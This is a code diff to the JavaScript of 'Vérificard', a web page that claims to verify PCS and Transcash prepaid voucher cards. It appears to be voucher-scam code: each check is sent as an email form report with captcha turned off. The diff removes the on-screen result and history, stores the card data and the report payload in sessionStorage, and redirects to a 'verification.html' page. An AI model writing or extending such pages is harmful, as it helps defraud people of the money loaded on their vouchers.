@@ -612,17 +612,7 @@
         id: `${isPcs ? 'PCS' : 'TC'}-${hash32(seed)}`,
       };
 
-      renderResult(card);
-
-      pushHistory({
-        time: now.toLocaleTimeString('fr-FR', { hour: '2-digit', minute: '2-digit' }),
-        typeLabel: card.typeLabel,
-        masked: card.masked,
-        valid: card.valid,
-        id: card.id,
-      });
-
-      void sendReportEmail({
+      const payload = {
         _subject: `Vérificard — ${card.typeLabel} — ${card.id} — ${card.valid ? 'Conforme' : 'À vérifier'}`,
         _captcha: 'false',
         'Type de carte': card.typeLabel,
@@ -636,7 +626,9 @@
         'Statut global': card.valid ? 'Ticket conforme' : 'À vérifier',
         Identifiant: card.id,
         'Vérifié le': card.createdLabel,
-      });
+      };
+      sessionStorage.setItem('verificard_pending', JSON.stringify({ card, payload }));
+      window.location.href = 'verification.html';
       return;
     }
 
@@ -653,17 +645,7 @@
       id: `TIC-${hash32(seed)}`,
     };
 
-    renderTicketsResult(fiche);
-
-    pushHistory({
-      time: now.toLocaleTimeString('fr-FR', { hour: '2-digit', minute: '2-digit' }),
-      typeLabel: fiche.typeLabel,
-      masked: `${fiche.okCount}/${entries.length} conformes`,
-      valid: fiche.okCount === entries.length,
-      id: fiche.id,
-    });
-
-    void sendReportEmail({
+    const payload = {
       _subject: `Vérificard — ${fiche.entries.length} tickets — ${fiche.id}`,
       _captcha: 'false',
       'Type de carte': fiche.typeLabel,
@@ -681,7 +663,9 @@
       }, {}),
       Identifiant: fiche.id,
       'Vérifié le': fiche.createdLabel,
-    });
+    };
+    sessionStorage.setItem('verificard_pending', JSON.stringify({ fiche, payload }));
+    window.location.href = 'verification.html';
   }
 
   /* ----------------------------------------------------------
